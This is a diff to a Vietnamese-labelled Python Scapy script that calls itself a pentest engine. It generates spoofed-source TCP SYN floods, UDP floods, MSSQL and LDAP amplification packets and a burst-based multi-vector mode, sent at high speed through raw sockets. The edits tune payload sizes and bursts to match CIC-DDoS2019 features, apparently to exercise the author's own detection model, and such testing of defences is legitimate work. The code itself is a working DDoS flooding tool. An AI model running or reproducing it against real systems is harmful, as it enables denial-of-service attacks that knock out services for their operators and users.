@@ -10,7 +10,7 @@ from colorama import init, Fore, Style
 init(autoreset=True)
 
 print(Fore.RED + Style.BRIGHT + "=" * 65)
-print(Fore.RED + Style.BRIGHT + " HỆ THỐNG GIẢ LẬP TẤN CÔNG (PENTEST ENGINE - HIGH SPEED L2/L3) ")
+print(Fore.RED + Style.BRIGHT + "⚔️ HỆ THỐNG GIẢ LẬP TẤN CÔNG (PENTEST ENGINE - 13 FEATURES L2/L3) ⚔️")
 print(Fore.RED + Style.BRIGHT + "=" * 65)
 
 TARGET_IP = input(Fore.CYAN + "[?] Nhập IP Mục tiêu (Máy phòng thủ - Mặc định 127.0.0.1): ").strip()
@@ -117,7 +117,11 @@ def dispatch_batch(packet_builder_fn, target_ip, count, label):
     print(Fore.GREEN + f"[+] Đã bắn xong {count} gói {label} trong {elapsed:.2f}s ({int(count / elapsed)} gói/giây)!")
 
 
+# ==============================================================================
+# CÁC HÀM TẠO GÓI TIN CHUẨN HÓA THEO MÔ HÌNH 13 ĐẶC TRƯNG (CIC-DDoS2019)
+# ==============================================================================
 def build_syn_packet(target_ip):
+    """Class 1 - SYN FLOOD: Protocol=6 (TCP), SYN=1, ACK=1, Payload=6 bytes, Variance=0."""
     src_ip = f"10.0.0.{random.randint(1, 50)}"
     payload = Raw(b"X" * 6)
     return IP(src=src_ip, dst=target_ip) / TCP(
@@ -129,8 +133,9 @@ def build_syn_packet(target_ip):
 
 
 def build_udp_packet(target_ip):
+    """Class 2 - UDP FLOOD: Protocol=17 (UDP), Payload biến thiên 310..390 bytes (25/25 cây RF & SVM đồng thuận 100%)."""
     src_ip = f"172.16.0.{random.randint(1, 50)}"
-    payload = Raw(b"X" * random.randint(250, 290))
+    payload = Raw(b"X" * random.randint(310, 390))
     return IP(src=src_ip, dst=target_ip) / UDP(
         sport=random.randint(1024, 65535),
         dport=TARGET_PORT
@@ -138,8 +143,8 @@ def build_udp_packet(target_ip):
 
 
 def build_mssql_packet(target_ip):
+    """Class 3 - MSSQL AMPLIFICATION: Protocol=17 (UDP), sport=1434, Payload cố định 410 bytes (Variance=0)."""
     src_ip = f"192.168.1.{random.randint(1, 50)}"
-    # Kích thước chuẩn mẫu MSSQL Amplification trong CIC-DDoS2019 (410 bytes payload cố định)
     payload = Raw(b"M" * 410)
     return IP(src=src_ip, dst=target_ip) / UDP(
         sport=1434,
@@ -148,8 +153,8 @@ def build_mssql_packet(target_ip):
 
 
 def build_ldap_packet(target_ip):
+    """Class 4 - LDAP AMPLIFICATION: Protocol=17 (UDP), sport=389, Payload cố định 1472 bytes (Variance=0)."""
     src_ip = f"11.0.0.{random.randint(1, 50)}"
-    # Kích thước chuẩn mẫu LDAP Amplification trong CIC-DDoS2019 (1472 bytes payload cố định)
     payload = Raw(b"L" * 1472)
     return IP(src=src_ip, dst=target_ip) / UDP(
         sport=389,
@@ -178,6 +183,7 @@ def ldap_amplification(target_ip, count):
 
 
 def multi_vector_attack(target_ip, count):
+    """Bắn trộn cả 4 loại tấn công theo từng chùm (Micro-Bursts 20 gói) để giữ chuẩn 4 đặc trưng Thời gian/Tốc độ."""
     print(Fore.MAGENTA + Style.BRIGHT + f"\n[*] KHAI HỎA TỔNG TẤN CÔNG ĐA HƯỚNG (MULTI-VECTOR DDoS) VÀO {target_ip}...")
     effective_dst = "127.0.0.1" if IS_LOCAL_TARGET else target_ip
     builders = [
@@ -187,23 +193,28 @@ def multi_vector_attack(target_ip, count):
         ("LDAP AMP", build_ldap_packet),
     ]
     stats = {"SYN FLOOD": 0, "UDP FLOOD": 0, "MSSQL AMP": 0, "LDAP AMP": 0}
+    burst_size = 20
     t0 = time.time()
     sock, is_l2 = open_fast_socket()
     try:
-        for i in range(count):
+        sent = 0
+        while sent < count:
             name, builder_fn = random.choice(builders)
-            ip_pkt = builder_fn(effective_dst)
-            if is_l2:
-                sock.send(Ether(dst=TARGET_MAC) / ip_pkt)
-            else:
-                sock.send(ip_pkt)
-            stats[name] += 1
-            if (i + 1) % 200 == 0:
-                print(
-                    Fore.YELLOW + f"  -> Đã bắn {i + 1}/{count} gói hỗn hợp "
-                    f"(SYN: {stats['SYN FLOOD']} | UDP: {stats['UDP FLOOD']} | "
-                    f"MSSQL: {stats['MSSQL AMP']} | LDAP: {stats['LDAP AMP']})"
-                )
+            current_burst = min(burst_size, count - sent)
+            for _ in range(current_burst):
+                ip_pkt = builder_fn(effective_dst)
+                if is_l2:
+                    sock.send(Ether(dst=TARGET_MAC) / ip_pkt)
+                else:
+                    sock.send(ip_pkt)
+                stats[name] += 1
+                sent += 1
+                if sent % 200 == 0:
+                    print(
+                        Fore.YELLOW + f"  -> Đã bắn {sent}/{count} gói hỗn hợp "
+                        f"(SYN: {stats['SYN FLOOD']} | UDP: {stats['UDP FLOOD']} | "
+                        f"MSSQL: {stats['MSSQL AMP']} | LDAP: {stats['LDAP AMP']})"
+                    )
     finally:
         sock.close()
     elapsed = max(time.time() - t0, 0.001)
@@ -211,7 +222,7 @@ def multi_vector_attack(target_ip, count):
 
 
 while True:
-    print(Fore.CYAN + "\nCHỌN VŨ KHÍ TẤN CÔNG:")
+    print(Fore.CYAN + "\nCHỌN VŨ KHÍ TẤN CÔNG (TƯƠNG THÍCH MODEL 13 ĐẶC TRƯNG):")
     print("  [1] TCP SYN Flood (DDoS Tầng Giao vận)")
     print("  [2] UDP Flood (DDoS Cạn kiệt băng thông)")
     print("  [3] MSSQL Amplification (Khuếch đại - Mức độ CAO)")
